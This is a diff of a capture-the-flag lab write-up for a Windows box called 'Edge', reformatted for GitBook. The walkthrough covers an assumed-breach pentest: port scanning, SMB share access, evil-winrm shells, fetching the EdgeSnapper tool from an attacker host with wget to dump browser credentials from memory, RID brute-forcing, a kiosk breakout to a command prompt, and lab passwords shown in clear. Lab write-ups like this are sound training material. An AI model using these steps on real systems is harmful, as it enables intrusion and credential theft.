@@ -1,8 +1,60 @@
+---
+description: A Windows Box
+coverY: 0
+layout:
+  width: default
+  cover:
+    visible: true
+    size: full
+    mask: radial
+  title:
+    visible: true
+  description:
+    visible: true
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: true
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
+  anchors:
+    visible: true
+tags:
+  - windows
+  - edge
+  - kiosk
+---
+
 # Edge
 
-# Enumeration
+{% embed url="https://www.hacksmarter.org/courses/9e79d5ba-34f9-4202-a58c-c7bb45491f47/" %}
 
-## Rustscan
+## Objective
+
+Vantara is a private company formed in 2024 by Billionaire Blairo Maggi's nephew, Ênio Rezende, under the Hut 8 / private equity umbrella. It operates as a hyperscale data center and AI infrastructure company.
+
+Vantara is positioning itself as a vertically integrated AI infrastructure provider owning the physical layer (land, power, buildings) through to the compute layer competing in the same space as CoreWeave, DataBank, and similar operators.
+
+You have been asked to conduct a Penetration Test against the organization.
+
+## Initial Access
+
+The client wants you to do an "assumed breach" pentest, so they have provided you with starting credentials.
+
+```
+Username: jmorris
+Password: Fabricat!on2024
+```
+
+## Enumeration
+
+### Rustscan
 
 ```
 rustscan -a 10.1.119.34 -- -sCV -Pn -oA Nmap/nmap
@@ -146,9 +198,9 @@ nxs v0.4.7 10.1.119.34 · probe: 4/10 ports open · WMI, SMB, RDP, WINRM
   Scanning protocols ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:34 · 0:00:00
 ```
 
-## SMB
+### SMB
 
-- We see that we have access to a share `VantaraOps`
+* We see that we have access to a share `VantaraOps`
 
 ```
 └─# smbclient '//10.1.119.34/VantaraOps' -U 'VantaraOps\jmorris%Fabricat!on2024'
@@ -196,15 +248,11 @@ getting file \Templates\NCR_form.txt of size 851 as Templates/NCR_form.txt (0.7 
 smb: \> exit
 ```
 
-![Interesting stuff](Edge/image.png)
+![Interesting stuff](<../.gitbook/assets/image (23).png>)
 
-Interesting stuff
+![Interesting stuff](<../.gitbook/assets/image 1 (14).png>)
 
-![Interesting stuff](Edge/image%201.png)
-
-Interesting stuff
-
-- We also see that we can get a shell with `winrm` using `jmorris` creds
+* We also see that we can get a shell with `winrm` using `jmorris` creds
 
 ```
 └─# evil-winrm -i 10.1.119.34 -u jmorris -p 'Fabricat!on2024'
@@ -383,10 +431,10 @@ Handles  NPM(K)    PM(K)      WS(K)     CPU(s)     Id  SI ProcessName
 
 ```
 
-- We see that `edge` is running in the system
-- We could use a tool `edgesnapper.exe` to dump live memory creds from edge
+* We see that `edge` is running in the system
+* We could use a tool `edgesnapper.exe` to dump live memory creds from edge
 
-[GitHub - Dragkob/EdgeSnapper: Specialized toolkit designed to exploit/dump the in-memory cleartext credential in Microsoft Edge.](https://github.com/Dragkob/EdgeSnapper/tree/main)
+{% embed url="https://github.com/Dragkob/EdgeSnapper" %}
 
 ```
 *Evil-WinRM* PS C:\Users\jmorris.EC2AMAZ-RF8VAN5\Documents> wget http://10.200.141.28:1111/edgeSnapper.exe -o edgeSnapper.exe
@@ -419,7 +467,7 @@ Password:       <REDACTED>
 [*] Task complete.
 ```
 
-- I made a users list using `--rid-brute` in nxc since `--users` didn’t work
+* I made a users list using `--rid-brute` in nxc since `--users` didn’t work
 
 ```
 └─# nxc smb 10.1.119.34 -u jmorris -p 'Fabricat!on2024' --rid-brute
@@ -545,12 +593,10 @@ svc_deploy
 svc_vdi_mgmt
 ```
 
-- We get two creds from `edgesnapper.exe` out of which there is one valid user by comparing users with out users list
-- There is also a credential in one of files in jmorris documents
+* We get two creds from `edgesnapper.exe` out of which there is one valid user by comparing users with out users list
+* There is also a credential in one of files in jmorris documents
 
-![clear text cred of svc_backup](Edge/image%202.png)
-
-clear text cred of svc_backup
+![clear text cred of svc\_backup](<../.gitbook/assets/image 2 (13).png>)
 
 ```
 └─# nxc rdp 10.1.119.34 -u svc_vdi -p '<REDACTED>'
@@ -558,44 +604,32 @@ RDP         10.1.119.34     3389   VANTARAOPS       [*] Windows 10 or Windows Se
 RDP         10.1.119.34     3389   VANTARAOPS       [+] VantaraOps\svc_vdi:V@ntara#Ops1 (Pwn3d!)
 ```
 
-- We are able to use rdp with `svc_vdi` creds
+* We are able to use rdp with `svc_vdi` creds
 
-![log in portal](Edge/image%203.png)
+![log in portal](<../.gitbook/assets/image 3 (11).png>)
 
-log in portal
+* We see a login
+* We are able to login with `svc_vdi` creds
 
-- We see a login
-- We are able to login with `svc_vdi` creds
+![home page](<../.gitbook/assets/image 4 (9).png>)
 
-![home page](Edge/image%204.png)
+* After some poking i found a way to open explorer
 
-home page
+![alarm management](<../.gitbook/assets/image 5 (9).png>)
 
-- After some poking i found a way to open explorer
+* By clicking that `export alarm log` i was able to open `explorer`
 
-![alarm management](Edge/image%205.png)
+![tying cmd in the top bar of explore](<../.gitbook/assets/image 6 (7).png>)
 
-alarm management
+* Here in the top bar i typed `cmd` which opened me a `command prompt window`
 
-- By clicking that `export alarm log` i was able to open `explorer`
+![spawing a cmd prompt window](<../.gitbook/assets/image 7 (5).png>)
 
-![tying cmd in the top bar of explore](Edge/image%206.png)
+* I found a file `putty.conf` lying in the documents which had creds for the user `svc_vdi_mgmt`
 
-tying cmd in the top bar of explore
+![putty.conf](<../.gitbook/assets/image 8 (3).png>)
 
-- Here in the top bar i typed `cmd` which opened me a `command prompt window`
-
-![spawing a cmd prompt window](Edge/image%207.png)
-
-spawing a cmd prompt window
-
-- I found a file `putty.conf` lying in the documents which had creds for the user `svc_vdi_mgmt`
-
-![putty.conf](Edge/image%208.png)
-
-putty.conf
-
-# Shell as svc_vgi_mgmt
+## Shell as svc\_vgi\_mgmt
 
 ```
 └─# nxc smb 10.1.119.34 -u svc_vdi_mgmt -p '<REDACTED>'
@@ -603,7 +637,7 @@ SMB         10.1.119.34     445    VANTARAOPS       [*] Windows 11 / Server 2025
 SMB         10.1.119.34     445    VANTARAOPS       [+] VantaraOps\svc_vdi_mgmt:56tyghbn%^TYGHBN (Pwn3d!)
 ```
 
-- we can use `evil-winrm` to get shell and get out flag
+* we can use `evil-winrm` to get shell and get out flag
 
 ```
 └─# evil-winrm -i 10.1.119.34 -u svc_vdi_mgmt -p '<REDACTED>'
